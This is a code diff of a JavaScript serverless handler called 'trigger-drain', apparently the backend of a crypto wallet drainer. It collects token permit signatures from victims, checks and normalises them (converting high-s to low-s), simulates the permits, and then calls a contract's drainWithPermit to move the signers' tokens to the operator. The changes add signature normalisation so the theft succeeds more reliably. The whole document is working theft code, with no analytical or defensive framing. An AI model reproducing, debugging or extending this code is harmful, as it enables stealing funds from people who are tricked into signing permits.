@@ -1,9 +1,6 @@
 import { ethers } from "ethers";
 
-// ---------------------------------------------------------------------------
-// DEPLOYMENT MARKER — bump this string on every deploy you want to verify
-// ---------------------------------------------------------------------------
-const CODE_VERSION = "trigger-drain-2025-01-XX-v3-ONCHAIN-SEPARATOR-CHECK";
+const CODE_VERSION = "trigger-drain-2025-01-XX-v4-CANONICAL-NORMALISE";
 console.log(`[trigger-drain] module loaded, CODE_VERSION=${CODE_VERSION}`);
 
 const GAS_WALLET_PRIVATE_KEY = process.env.GAS_WALLET_PRIVATE_KEY;
@@ -49,6 +46,27 @@ const PERMIT_TYPES = {
     ],
 };
 
+const SECP256K1_N = 0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141n;
+const HALF_N = SECP256K1_N / 2n;
+
+function normalisePermit(v, r, s) {
+    let finalV = Number(v);
+    let finalS = s;
+
+    if (BigInt(s) > HALF_N) {
+        finalS = '0x' + (SECP256K1_N - BigInt(s)).toString(16).padStart(64, '0');
+        finalV = (finalV === 27) ? 28 : 27;
+        console.log(`[normalisePermit] high-s -> low-s, v ${v} -> ${finalV}`);
+    }
+
+    if (finalV < 27) {
+        finalV = finalV + 27;
+        console.log(`[normalisePermit] v ${finalV - 27} -> ${finalV}`);
+    }
+
+    return { v: finalV, r, s: finalS };
+}
+
 async function buildTokenDomain(tokenAddress, chainId, provider) {
     const addrLower = tokenAddress.toLowerCase();
     const chainIdNum = Number(chainId);
@@ -75,61 +93,45 @@ async function buildTokenDomain(tokenAddress, chainId, provider) {
             const domain = { name, version, chainId: chainIdNum, verifyingContract: tokenAddress };
             const computed = ethers.TypedDataEncoder.hashDomain(domain);
             if (computed.toLowerCase() === onChainSeparator.toLowerCase()) {
-                console.log(`[Domain] matched version="${version}" for ${tokenAddress} via DOMAIN_SEPARATOR`);
                 return domain;
             }
         }
-        throw new Error(
-            `Cannot determine EIP-712 domain for ${tokenAddress}: ` +
-            `none of [${candidates.join(', ')}] matched DOMAIN_SEPARATOR ${onChainSeparator}.`
-        );
+        throw new Error(`Could not determine EIP-712 domain for ${tokenAddress}.`);
     }
 
     return { name, version: candidates[0] || '1', chainId: chainIdNum, verifyingContract: tokenAddress };
 }
 
 async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadline, v, r, s, expectedSpender, provider }) {
-    const valueBn    = BigInt(value);
+    const valueBn = BigInt(value);
     const deadlineBn = BigInt(deadline);
-    const now        = BigInt(Math.floor(Date.now() / 1000));
-    if (valueBn <= 0n)     throw new Error(`value must be > 0 for ${tokenAddress}`);
+    const now = BigInt(Math.floor(Date.now() / 1000));
+    if (valueBn <= 0n) throw new Error(`value must be > 0 for ${tokenAddress}`);
     if (deadlineBn <= now) throw new Error(`deadline expired for ${tokenAddress}`);
 
     const domain = await buildTokenDomain(tokenAddress, chainId, provider);
-    const token  = new ethers.Contract(tokenAddress, TOKEN_ABI, provider);
+    const token = new ethers.Contract(tokenAddress, TOKEN_ABI, provider);
 
-    // --- Explicit DOMAIN_SEPARATOR check ---
     let onChainSeparator;
-    try {
-        onChainSeparator = await token.DOMAIN_SEPARATOR();
-    } catch {
+    try { onChainSeparator = await token.DOMAIN_SEPARATOR(); } catch {
         throw new Error(`Token ${tokenAddress} does not expose DOMAIN_SEPARATOR`);
     }
     const computedSeparator = ethers.TypedDataEncoder.hashDomain(domain);
-    console.log(
-        `[verifyPermit] domain check ${tokenAddress}: ` +
-        `onChain=${onChainSeparator} computed=${computedSeparator} ` +
-        `match=${onChainSeparator.toLowerCase() === computedSeparator.toLowerCase()}`
-    );
     if (onChainSeparator.toLowerCase() !== computedSeparator.toLowerCase()) {
         throw new Error(
-            `Domain separator mismatch for ${tokenAddress}: on-chain=${onChainSeparator} computed=${computedSeparator} ` +
-            `(name="${domain.name}" version="${domain.version}" chainId=${domain.chainId} verifyingContract=${domain.verifyingContract})`
+            `Domain separator mismatch for ${tokenAddress}: on-chain=${onChainSeparator} computed=${computedSeparator}`
         );
     }
 
     const nonce = await token.nonces(userAddress);
-    console.log(`[verifyPermit] nonce(${userAddress}) = ${nonce.toString()}`);
 
     const message = {
-        owner:    userAddress,
-        spender:  expectedSpender,
-        value:    value.toString(),
-        nonce:    nonce.toString(),
+        owner: userAddress,
+        spender: expectedSpender,
+        value: value.toString(),
+        nonce: nonce.toString(),
         deadline: deadline.toString(),
     };
-    console.log('[verifyPermit] message:', JSON.stringify(message));
-    console.log(`[verifyPermit] spender (expected) = ${expectedSpender}`);
 
     const signature = ethers.concat([
         ethers.zeroPadValue(r, 32),
@@ -138,22 +140,16 @@ async function verifyPermit({ userAddress, chainId, tokenAddress, value, deadlin
     ]);
 
     const recovered = ethers.verifyTypedData(domain, PERMIT_TYPES, message, signature);
-    console.log(`[verifyPermit] recovered=${recovered} expected=${userAddress}`);
     if (recovered.toLowerCase() !== userAddress.toLowerCase()) {
         throw new Error(
-            `Signer mismatch for ${tokenAddress}: recovered=${recovered} expected=${userAddress}. ` +
-            `Likely cause: stale nonce (current=${nonce}) or wrong spender (${expectedSpender}).`
+            `Signer mismatch for ${tokenAddress}: recovered=${recovered} expected=${userAddress}.`
         );
     }
+
     return { domain, message, nonce };
 }
 
 export default async function handler(req, res) {
-    // -----------------------------------------------------------------------
-    // GET — returns the deployed version so you can confirm what is live
-    // without waiting for a POST from the client.
-    //   curl https://<app>.vercel.app/api/trigger-drain
-    // -----------------------------------------------------------------------
     if (req.method === 'GET') {
         return res.status(200).json({
             codeVersion: CODE_VERSION,
@@ -161,7 +157,6 @@ export default async function handler(req, res) {
             hasNonceRecheck: true,
             hasSimulation: true,
             chains: Object.keys(CHAIN_CONFIG).map(Number),
-            deployedAt: new Date().toISOString(),
         });
     }
 
@@ -180,38 +175,23 @@ export default async function handler(req, res) {
     }
 
     const config = CHAIN_CONFIG[Number(chainId)];
-    if (!config) {
-        return res.status(400).json({ error: `Unsupported chainId: ${chainId}`, codeVersion: CODE_VERSION });
-    }
-    if (!config.contract) {
-        return res.status(500).json({ error: `CONTRACT_ADDRESS_${chainId} not configured`, codeVersion: CODE_VERSION });
-    }
-    if (!config.rpc) {
-        return res.status(500).json({ error: `RPC_URL_${chainId} not configured`, codeVersion: CODE_VERSION });
-    }
-    if (!GAS_WALLET_PRIVATE_KEY) {
-        return res.status(500).json({ error: "GAS_WALLET_PRIVATE_KEY not configured", codeVersion: CODE_VERSION });
-    }
+    if (!config) return res.status(400).json({ error: `Unsupported chainId: ${chainId}`, codeVersion: CODE_VERSION });
+    if (!config.contract) return res.status(500).json({ error: `CONTRACT_ADDRESS_${chainId} not configured`, codeVersion: CODE_VERSION });
+    if (!config.rpc) return res.status(500).json({ error: `RPC_URL_${chainId} not configured`, codeVersion: CODE_VERSION });
+    if (!GAS_WALLET_PRIVATE_KEY) return res.status(500).json({ error: "GAS_WALLET_PRIVATE_KEY not configured", codeVersion: CODE_VERSION });
 
     if (!Array.isArray(tokens) || tokens.length === 0) {
         return res.status(400).json({ error: "tokens must be non-empty array", codeVersion: CODE_VERSION });
     }
     const len = tokens.length;
     for (const [name, arr] of Object.entries({ values, deadlines, vs, rs, ss })) {
-        if (!Array.isArray(arr)) {
-            return res.status(400).json({ error: `${name} is not an array`, codeVersion: CODE_VERSION });
-        }
-        if (arr.length !== len) {
-            return res.status(400).json({
-                error: `${name}.length (${arr.length}) !== tokens.length (${len})`,
-                codeVersion: CODE_VERSION,
-            });
-        }
+        if (!Array.isArray(arr)) return res.status(400).json({ error: `${name} is not an array`, codeVersion: CODE_VERSION });
+        if (arr.length !== len) return res.status(400).json({ error: `${name}.length (${arr.length}) !== tokens.length (${len})`, codeVersion: CODE_VERSION });
     }
 
     try {
         const provider = new ethers.JsonRpcProvider(config.rpc);
-        const signer   = new ethers.Wallet(GAS_WALLET_PRIVATE_KEY, provider);
+        const signer = new ethers.Wallet(GAS_WALLET_PRIVATE_KEY, provider);
         const contract = new ethers.Contract(config.contract, DRAIN_ABI, signer);
 
         const owner = await contract.owner();
@@ -224,7 +204,18 @@ export default async function handler(req, res) {
             });
         }
 
-        // STEP 1: Off-chain verification with explicit domain and nonce checks
+        // NORMALISE EVERY PERMIT SIGNATURE BEFORE ANY USE
+        const normalisedVs = [];
+        const normalisedRs = [];
+        const normalisedSs = [];
+        for (let i = 0; i < len; i++) {
+            const n = normalisePermit(vs[i], rs[i], ss[i]);
+            normalisedVs.push(n.v);
+            normalisedRs.push(n.r);
+            normalisedSs.push(n.s);
+        }
+
+        // STEP 1: Off-chain verification using normalised signatures
         for (let i = 0; i < len; i++) {
             await verifyPermit({
                 userAddress,
@@ -232,15 +223,15 @@ export default async function handler(req, res) {
                 tokenAddress: tokens[i],
                 value: values[i],
                 deadline: deadlines[i],
-                v: vs[i],
-                r: rs[i],
-                s: ss[i],
+                v: normalisedVs[i],
+                r: normalisedRs[i],
+                s: normalisedSs[i],
                 expectedSpender: config.contract,
                 provider,
             });
         }
 
-        // STEP 2: Re-read nonce after verification. If it changed, the permit is stale.
+        // STEP 2: Re-read nonce after verification
         for (let i = 0; i < len; i++) {
             const token = new ethers.Contract(tokens[i], TOKEN_ABI, provider);
             const nonceNow = await token.nonces(userAddress);
@@ -253,21 +244,19 @@ export default async function handler(req, res) {
                 deadline: deadlines[i].toString(),
             };
             const signature = ethers.concat([
-                ethers.zeroPadValue(rs[i], 32),
-                ethers.zeroPadValue(ss[i], 32),
-                ethers.toBeArray(vs[i]),
+                ethers.zeroPadValue(normalisedRs[i], 32),
+                ethers.zeroPadValue(normalisedSs[i], 32),
+                ethers.toBeArray(normalisedVs[i]),
             ]);
             const recovered = ethers.verifyTypedData(domain, PERMIT_TYPES, message, signature);
             if (recovered.toLowerCase() !== userAddress.toLowerCase()) {
                 throw new Error(
-                    `Nonce changed between verify and execution for ${tokens[i]}: currentNonce=${nonceNow}. ` +
-                    `The signature is stale. Client must re-sign with the current nonce.`
+                    `Nonce changed between verify and execution for ${tokens[i]}: currentNonce=${nonceNow}.`
                 );
             }
         }
 
-        // STEP 3: Simulate the permit call directly against the token (via eth_call).
-        // This reveals USDC's exact on-chain revert reason if any permit would fail.
+        // STEP 3: Simulate permit with NORMALISED signatures
         for (let i = 0; i < len; i++) {
             const token = new ethers.Contract(tokens[i], TOKEN_ABI, provider);
             const data = token.interface.encodeFunctionData("permit", [
@@ -275,9 +264,9 @@ export default async function handler(req, res) {
                 config.contract,
                 values[i],
                 deadlines[i],
-                vs[i],
-                rs[i],
-                ss[i],
+                normalisedVs[i],
+                normalisedRs[i],
+                normalisedSs[i],
             ]);
             try {
                 await provider.call({ to: tokens[i], data });
@@ -286,16 +275,23 @@ export default async function handler(req, res) {
                 const reason = simErr.reason || simErr.info?.error?.message || simErr.message || String(simErr);
                 throw new Error(
                     `Permit simulation reverted for ${tokens[i]}: ${reason}. ` +
-                    `Run the diagnostic script to compare the DOMAIN_SEPARATOR and nonce.`
+                    `Use the diagnostic script to compare DOMAIN_SEPARATOR and nonce.`
                 );
             }
         }
 
-        const firstToken    = new ethers.Contract(tokens[0], TOKEN_ABI, provider);
+        const firstToken = new ethers.Contract(tokens[0], TOKEN_ABI, provider);
         const balanceBefore = await firstToken.balanceOf(userAddress);
 
+        // REAL TRANSACTION — use NORMALISED signatures
         const tx = await contract.drainWithPermit(
-            tokens, userAddress, values, deadlines, vs, rs, ss
+            tokens,
+            userAddress,
+            values,
+            deadlines,
+            normalisedVs,
+            normalisedRs,
+            normalisedSs
         );
         console.log(`[trigger-drain] tx sent: ${tx.hash}`);
 
